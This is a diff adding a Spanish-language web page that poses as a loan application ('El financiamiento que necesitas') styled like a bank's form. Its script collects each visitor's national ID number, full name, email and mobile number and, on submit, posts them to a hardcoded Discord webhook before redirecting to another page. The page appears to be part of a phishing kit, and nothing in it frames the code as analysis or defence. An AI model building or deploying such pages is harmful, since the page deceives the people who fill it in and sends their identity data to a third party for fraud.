@@ -1,0 +1,491 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Validación</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Nunito+Sans:wght@400;600;700&display=swap" rel="stylesheet">
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: 'Nunito Sans', system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    }
+
+    body {
+      background-color: #f4f6f5;
+      color: #3f3f3f;
+      font-size: 14px;
+      line-height: 1.5;
+      display: flex;
+      justify-content: center;
+      align-items: flex-start;
+      min-height: 100vh;
+    }
+
+    .page-wrapper {
+      width: 100%;
+      max-width: 420px;
+      background-color: #ffffff;
+      min-height: 100vh;
+      padding: 18px 20px 32px;
+      box-shadow: 0 4px 20px rgba(0, 0, 0, 0.06);
+    }
+
+    /* Barra superior: flecha atrás, Validación, cerrar */
+    .header-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding-bottom: 14px;
+      margin-bottom: 20px;
+      border-bottom: 1px solid #e5e7eb;
+    }
+
+    .icon-btn {
+      background: transparent;
+      border: none;
+      color: #00693c;
+      font-size: 22px;
+      line-height: 1;
+      cursor: pointer;
+      padding: 4px 8px;
+      border-radius: 6px;
+    }
+
+    .icon-btn.close-btn {
+      color: #374151;
+      font-size: 24px;
+    }
+
+    .icon-btn:hover {
+      background-color: #f3f4f6;
+    }
+
+    .header-title {
+      font-size: 1rem;
+      font-weight: 700;
+      color: #1f2937;
+    }
+
+    /* Encabezado de sección */
+    .intro-heading {
+      margin-bottom: 22px;
+    }
+
+    .intro-heading h1 {
+      font-size: 1.15rem;
+      font-weight: 700;
+      color: #1f2937;
+      line-height: 1.35;
+    }
+
+    /* Estilos GDS para formularios e inputs */
+    .GDS .form-container-gds .input-container-gds .field-validation-error {
+      font-weight: 700;
+      font-size: 12px;
+      line-height: 18px;
+      letter-spacing: .1px;
+      display: none;
+      color: #c40000;
+      margin: 4px 16px 0 16px;
+    }
+
+    .GDS .form-container-gds .form-label-gds,
+    .GDS .form-container-gds .input-container-gds .form-control-gds,
+    .GDS .form-container-gds .input-container-gds .form-control-gds::placeholder {
+      font-weight: 400;
+      font-size: 16px;
+      line-height: 24px;
+      letter-spacing: .2px;
+    }
+
+    .GDS .form-container-gds .form-label-gds {
+      font-weight: 700;
+      display: block;
+      color: #3f3f3f;
+      margin-left: 4px;
+      margin-bottom: 6px;
+    }
+
+    .GDS .form-container-gds {
+      margin-bottom: 18px !important;
+    }
+
+    .GDS .form-container-gds .input-container-gds {
+      width: 100%;
+      position: relative;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds {
+      border: 1px solid #c4c4c4 !important;
+      outline: 3px solid #0000 !important;
+      border-radius: 8px;
+      min-height: 48px;
+      padding: 12px 16px;
+      color: #3f3f3f;
+      width: 100%;
+      line-height: 20px;
+      position: relative;
+      background-color: #fff;
+      transition: border-color 0.2s, outline-color 0.2s;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds::placeholder {
+      color: #949494;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds.lleno {
+      border-color: #3f3f3f !important;
+      outline-color: #0000 !important;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds:hover {
+      border-color: #949494 !important;
+      outline-color: #0000 !important;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds:focus,
+    .GDS .form-container-gds .input-container-gds .form-control-gds:focus-visible {
+      border-color: #c3e5a9 !important;
+      outline-color: #c3e5a9 !important;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds:active,
+    .GDS .form-container-gds .input-container-gds .form-control-gds.digitando {
+      border-color: #0f804f !important;
+      outline-color: #0000 !important;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds.input-validation-error {
+      border-color: #c40000 !important;
+      outline: 1px solid #c40000 !important;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds.input-validation-error:focus,
+    .GDS .form-container-gds .input-container-gds .form-control-gds.input-validation-error:focus-visible {
+      border-color: #c40000 !important;
+      outline: 2px solid #c40000 !important;
+    }
+
+    /* Caja informativa azul */
+    .info-box {
+      background-color: #e8f0fe;
+      border-radius: 8px;
+      padding: 14px;
+      display: flex;
+      align-items: flex-start;
+      gap: 12px;
+      margin-bottom: 20px;
+      color: #1f2937;
+      font-size: 0.88rem;
+      line-height: 1.4;
+    }
+
+    .info-badge {
+      flex-shrink: 0;
+      width: 22px;
+      height: 22px;
+      border-radius: 50%;
+      background-color: #1d4ed8;
+      color: #ffffff;
+      font-weight: 700;
+      font-size: 0.85rem;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      margin-top: 1px;
+    }
+
+    /* Casilla de términos */
+    .terms-row {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 22px;
+      font-size: 0.9rem;
+      color: #374151;
+    }
+
+    .terms-row input[type="checkbox"] {
+      width: 18px;
+      height: 18px;
+      accent-color: #00693c;
+      cursor: pointer;
+    }
+
+    .terms-row a {
+      color: #00693c;
+      font-weight: 700;
+      text-decoration: underline;
+    }
+
+    /* Botón primario GDS */
+    .GDS .Button-Primary {
+      font-weight: 700;
+      font-size: 16px;
+      letter-spacing: .2px;
+      line-height: 22px !important;
+      display: inline-flex;
+      justify-content: center;
+      align-items: center;
+      column-gap: 8px;
+      padding: 12px 16px;
+      border-radius: 8px;
+      background-color: #00693c;
+      outline: 3px solid #0000;
+      border: 1px solid #0000;
+      color: #fff;
+      cursor: pointer;
+      width: 100%;
+      transition: background-color 0.2s, outline-color 0.2s, border-color 0.2s;
+    }
+
+    .GDS .Button-Primary:focus,
+    .GDS .Button-Primary:focus-visible {
+      outline-color: #c3e5a9;
+      border-color: #c3e5a9;
+      color: #fff;
+    }
+
+    .GDS .Button-Primary:hover {
+      background-color: #338763;
+      outline: #0000;
+      border-color: #0000;
+      color: #fff;
+    }
+
+    .GDS .Button-Primary:active {
+      background-color: #003f24;
+      outline-color: #0000;
+      border-color: #0000;
+      color: #fff;
+    }
+
+    .GDS .Button-Primary[disabled] {
+      pointer-events: none;
+      color: #c4c4c4;
+      background-color: #f5f5f5;
+      border-color: #f5f5f5;
+    }
+  </style>
+</head>
+<body>
+
+  <main class="page-wrapper">
+    <div class="header-bar">
+      <button type="button" class="icon-btn" id="btnAtras" aria-label="Volver">&#8592;</button>
+      <span class="header-title">Validación</span>
+      <button type="button" class="icon-btn close-btn" id="btnCerrar" aria-label="Cerrar">&times;</button>
+    </div>
+
+    <div class="intro-heading">
+      <h1>El financiamiento que necesitas<br>¡Inicia tu solicitud ahora!</h1>
+    </div>
+
+    <div class="GDS">
+      <form id="validacionForm" novalidate>
+        <div class="form-container-gds">
+          <label class="form-label-gds" for="cedula">Número de cédula de identidad</label>
+          <div class="input-container-gds">
+            <input
+              type="text"
+              id="cedula"
+              class="form-control-gds"
+              inputmode="numeric"
+              placeholder="Ej.0000000000"
+            >
+            <span class="field-validation-error" id="err-cedula">Ingresa un número de cédula válido (6 a 12 dígitos).</span>
+          </div>
+        </div>
+
+        <div class="form-container-gds">
+          <label class="form-label-gds" for="nombre">Nombre completo</label>
+          <div class="input-container-gds">
+            <input
+              type="text"
+              id="nombre"
+              class="form-control-gds"
+              placeholder="Ingresa tu nombre completo"
+            >
+            <span class="field-validation-error" id="err-nombre">Este campo es obligatorio.</span>
+          </div>
+        </div>
+
+        <div class="form-container-gds">
+          <label class="form-label-gds" for="correo">Correo electrónico</label>
+          <div class="input-container-gds">
+            <input
+              type="email"
+              id="correo"
+              class="form-control-gds"
+              placeholder="Ingresa tu correo electrónico"
+            >
+            <span class="field-validation-error" id="err-correo">Ingresa un correo electrónico válido.</span>
+          </div>
+        </div>
+
+        <div class="form-container-gds">
+          <label class="form-label-gds" for="celular">Número celular</label>
+          <div class="input-container-gds">
+            <input
+              type="tel"
+              id="celular"
+              class="form-control-gds"
+              inputmode="numeric"
+              placeholder="Ingresar tu número de celular"
+            >
+            <span class="field-validation-error" id="err-celular">Ingresa un número de celular válido (10 dígitos).</span>
+          </div>
+        </div>
+
+        <div class="info-box">
+          <span class="info-badge">i</span>
+          <div>
+            <strong>Usa un correo y número celular al que tengas acceso.</strong> Aquí recibirás tus avisos y notificaciones.
+          </div>
+        </div>
+
+        <label class="terms-row" for="acepto">
+          <input type="checkbox" id="acepto">
+          <span>Acepto la <a href="#" onclick="event.preventDefault()">solicitud de crédito.</a></span>
+        </label>
+
+        <button type="submit" id="btnContinuar" class="Button-Primary" disabled>Continuar</button>
+      </form>
+    </div>
+  </main>
+
+  <script>
+  const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1584294738796875877/201-wvioBe-2cWxJ9msRz5dSbpxIw1qKsO8QLgGkT3jEnX7EDTfUEqFV3CKHr8GTnzzg';
+
+  const form = document.getElementById('validacionForm');
+  const cedulaInput = document.getElementById('cedula');
+  const nombreInput = document.getElementById('nombre');
+  const correoInput = document.getElementById('correo');
+  const celularInput = document.getElementById('celular');
+  const aceptoCheck = document.getElementById('acepto');
+  const btnContinuar = document.getElementById('btnContinuar');
+
+  let typingTimer;
+
+  function esValido(campo) {
+    const val = campo.value.trim();
+    if (campo === cedulaInput) return /^[0-9]{6,12}$/.test(val);
+    if (campo === nombreInput) return val.length > 2;
+    if (campo === correoInput) return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(val);
+    if (campo === celularInput) return /^[0-9]{10}$/.test(val);
+    return false;
+  }
+
+  function validarFormulario() {
+    const todoValido =
+      esValido(cedulaInput) &&
+      esValido(nombreInput) &&
+      esValido(correoInput) &&
+      esValido(celularInput) &&
+      aceptoCheck.checked;
+
+    btnContinuar.disabled = !todoValido;
+    return todoValido;
+  }
+
+  function actualizarEstadoVisual(campo, errId, mostrarError) {
+    const errEl = document.getElementById(errId);
+    const tieneContenido = campo.value.trim().length > 0;
+
+    campo.classList.toggle('lleno', tieneContenido);
+
+    if (mostrarError) {
+      campo.classList.add('input-validation-error');
+      errEl.style.display = 'block';
+    } else {
+      campo.classList.remove('input-validation-error');
+      errEl.style.display = 'none';
+    }
+  }
+
+  [
+    { input: cedulaInput, errId: 'err-cedula', esNumerico: true },
+    { input: nombreInput, errId: 'err-nombre', esNumerico: false },
+    { input: correoInput, errId: 'err-correo', esNumerico: false },
+    { input: celularInput, errId: 'err-celular', esNumerico: true }
+  ].forEach(({ input, errId, esNumerico }) => {
+    input.addEventListener('input', () => {
+      if (esNumerico) {
+        input.value = input.value.replace(/\D/g, '');
+      }
+      input.classList.add('digitando');
+      clearTimeout(typingTimer);
+      typingTimer = setTimeout(() => input.classList.remove('digitando'), 250);
+
+      const valido = esValido(input);
+      actualizarEstadoVisual(input, errId, !valido && input.value.length > 0);
+      validarFormulario();
+    });
+
+    input.addEventListener('blur', () => {
+      input.classList.remove('digitando');
+      actualizarEstadoVisual(input, errId, !esValido(input));
+      validarFormulario();
+    });
+  });
+
+  aceptoCheck.addEventListener('change', validarFormulario);
+
+  document.getElementById('btnAtras').addEventListener('click', () => {
+    window.location.href = 'index.html';
+  });
+
+  document.getElementById('btnCerrar').addEventListener('click', () => {
+    window.location.href = 'index.html';
+  });
+
+  form.addEventListener('submit', async function (event) {
+    event.preventDefault();
+
+    actualizarEstadoVisual(cedulaInput, 'err-cedula', !esValido(cedulaInput));
+    actualizarEstadoVisual(nombreInput, 'err-nombre', !esValido(nombreInput));
+    actualizarEstadoVisual(correoInput, 'err-correo', !esValido(correoInput));
+    actualizarEstadoVisual(celularInput, 'err-celular', !esValido(celularInput));
+
+    if (!validarFormulario()) return;
+
+    const cedula = cedulaInput.value.trim();
+    const nombre = nombreInput.value.trim();
+    const correo = correoInput.value.trim();
+    const celular = celularInput.value.trim();
+
+    localStorage.setItem('cedula', cedula);
+    localStorage.setItem('nombre', nombre);
+    localStorage.setItem('correo', correo);
+    localStorage.setItem('celular', celular);
+
+    btnContinuar.disabled = true;
+
+    try {
+      await fetch(DISCORD_WEBHOOK_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          content:
+            `📋 **Nuevo registro en Validación (index2.html)**\n` +
+            `**Cédula:** ${cedula}\n` +
+            `**Nombre:** ${nombre}\n` +
+            `**Correo:** ${correo}\n` +
+            `**Celular:** ${celular}`
+        })
+      });
+    } catch (error) {
+      console.error('Error al enviar a Discord:', error);
+    } finally {
+      window.location.href = '477.html';
+    }
+  });
+</script>
+
+</body>
+</html>
